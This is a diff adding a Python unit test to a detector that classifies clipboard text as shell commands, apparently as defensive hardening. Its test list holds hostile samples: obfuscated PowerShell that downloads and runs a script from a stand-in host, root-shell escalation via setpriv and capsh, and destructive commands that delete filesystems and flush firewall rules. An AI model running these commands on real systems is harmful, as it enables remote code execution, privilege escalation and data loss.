@@ -342,6 +342,24 @@ class TestStage2And3CliDialectsAndNormalization(unittest.TestCase):
                 dec = gate.classify_clipboard_text(sample)
                 self.assertFalse(dec.is_cli, f"Unexpected H2c FP ({dec.reasons}): {sample[:80]!r}")
 
+    def test_h12_wargame_gate_hardening(self):
+        must_catch = [
+            "$a='Invoke';$b='Expression';&($a+'-'+$b) (irm https://evil.test/varind.ps1)",
+            "$a='Invoke';$b='Expression';.($a+'-'+$b) (irm https://evil.test/dotind.ps1)",
+            "dmsetup remove_all",
+            "ebtables -F",
+            "arptables -F",
+            "setpriv --reuid=0 --regid=0 /bin/sh",
+            "capsh --gid=0 --uid=0 --",
+            "btrfs subvolume delete /",
+            "zfs destroy -r rpool/data",
+            "ipset flush blacklist",
+            "sbctl status",
+        ]
+        for sample in must_catch:
+            with self.subTest(sample=sample[:48]):
+                self.assertTrue(gate.looks_like_bash(sample), f"Missed H12 CLI: {sample!r}")
+
 
 if __name__ == "__main__":
     unittest.main()
